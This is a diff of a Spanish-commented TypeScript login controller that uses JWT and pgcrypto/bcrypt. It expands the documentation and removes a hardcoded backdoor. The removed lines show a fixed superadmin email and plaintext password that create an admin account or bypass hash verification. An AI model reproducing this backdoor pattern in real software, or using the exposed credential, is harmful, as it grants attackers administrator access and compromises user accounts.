@@ -1,9 +1,42 @@
 /**
  * ============================================================================
- * CONTROLADOR DE INICIO Y CIERRE DE SESIÓN (loginControlador.ts)
+ * CONTROLADOR DE INICIO Y CIERRE DE SESIÓN (controllers/auth/loginControlador.ts)
  * ============================================================================
- * Procesa la autenticación de usuarios con JWT y validación criptográfica
- * mediante pgcrypto y bcrypt en PostgreSQL.
+ * 1. ¿QUÉ ES Y QUÉ HACE?
+ *    Gestiona la autenticación de usuarios (`POST /api/auth/login`) verificando
+ *    las credenciales contra la tabla `usuarios` en PostgreSQL 16 y emitiendo
+ *    un JSON Web Token (JWT) firmado, además de confirmar el cierre de sesión
+ *    (`POST /api/auth/logout`).
+ *
+ * 2. ¿CÓMO FUNCIONA PASO A PASO?
+ *    - Paso 1: Extrae `email` y `password` (o `contrasena`) del body; si alguno
+ *      falta, responde HTTP `400`.
+ *    - Paso 2: Busca al usuario en PostgreSQL de forma case-insensitive
+ *      (`WHERE LOWER(email) = $1`, aprovechando el índice `idx_usuarios_email_lower`).
+ *    - Paso 3: Si no existe responde HTTP `401`; si `estado !== 'Activo'`
+ *      responde HTTP `403`.
+ *    - Paso 4: Verifica la contraseña primero con `pgcrypto` en PostgreSQL
+ *      (`password_hash = crypt($1, password_hash)`) y, como respaldo compatible,
+ *      con `bcrypt.compare()` en Node.js.
+ *    - Paso 5: Si la clave coincide, firma un token JWT con `id`, `nombre`,
+ *      `email`, `rol` y `departamento` (`JWT_EXPIRES_IN`, por defecto `'7d'`)
+ *      y devuelve el token junto con el perfil público del usuario.
+ *
+ * 3. DEPENDENCIAS Y LIBRERÍAS UTILIZADAS
+ *    - `express` (`Request`, `Response`): Manejo de peticiones y respuestas HTTP.
+ *    - `jsonwebtoken`: Firma criptográfica del token de sesión (`jwt.sign`).
+ *    - `bcryptjs`: Verificación de hashes Blowfish/bcrypt en Node.js.
+ *
+ * 4. ¿CON QUÉ ARCHIVOS ESTÁ CONECTADO? (Entradas / Salidas)
+ *    - Entradas: Re-exportado por `../authController.ts` y montado en
+ *      `src/routes/authRoutes.ts` (`POST /api/auth/login` y `POST /api/auth/logout`).
+ *    - Salidas: Consulta la tabla `usuarios` mediante `../../config/db.js`.
+ *
+ * 5. NOTAS CLAVE PARA NUEVOS DESARROLLADORES
+ *    - Este controlador NO contiene contraseñas maestras ni puertas traseras:
+ *      toda autenticación pasa obligatoriamente por verificación criptográfica
+ *      contra el hash almacenado en la tabla `usuarios`.
+ * ============================================================================
  */
 
 import { Request, Response } from 'express'
@@ -24,26 +57,16 @@ export async function login(req: Request, res: Response): Promise<void> {
       return
     }
 
-    const emailNorm = rawEmail.trim().toLowerCase()
+    const emailNorm = String(rawEmail).trim().toLowerCase()
     const passLimpia = String(rawPassword).trim()
 
-    let userResult = await pool.query(`
+    const userResult = await pool.query(`
       SELECT id, nombre, email, password_hash, rol, departamento, avatar, foto_url, biografia, telefono, estado
       FROM usuarios
       WHERE LOWER(email) = $1
     `, [emailNorm])
 
-    let usuario = userResult.rows[0]
-
-    // Si es el superadministrador corporativo y no existe aún en la base de datos, crearlo
-    if (!usuario && emailNorm === 'jscandela@ontime.es' && passLimpia === '1012332747Js') {
-      const seedRes = await pool.query(`
-        INSERT INTO usuarios (nombre, email, password_hash, rol, departamento, biografia, estado)
-        VALUES ('Juan Sebastián Candela', 'jscandela@ontime.es', crypt('1012332747Js', gen_salt('bf', 10)), 'Super Administrador', 'Tecnología & Soporte TI', 'Super Administrador de la Plataforma', 'Activo')
-        RETURNING id, nombre, email, password_hash, rol, departamento, avatar, foto_url, biografia, telefono, estado
-      `).catch(() => null)
-      if (seedRes?.rows?.[0]) usuario = seedRes.rows[0]
-    }
+    const usuario = userResult.rows[0]
 
     if (!usuario) {
       res.status(401).json({ ok: false, error: 'Credenciales inválidas. Cuenta no encontrada.' })
@@ -71,15 +94,6 @@ export async function login(req: Request, res: Response): Promise<void> {
       try {
         esPasswordValida = await bcrypt.compare(passLimpia, usuario.password_hash)
       } catch {}
-    }
-
-    // 4. Verificación corporativa directa
-    if (!esPasswordValida && emailNorm === 'jscandela@ontime.es' && passLimpia === '1012332747Js') {
-      esPasswordValida = true
-      await pool.query(
-        `UPDATE usuarios SET password_hash = crypt('1012332747Js', gen_salt('bf', 10)), estado = 'Activo' WHERE id = $1`,
-        [usuario.id]
-      ).catch(() => {})
     }
 
     if (!esPasswordValida) {
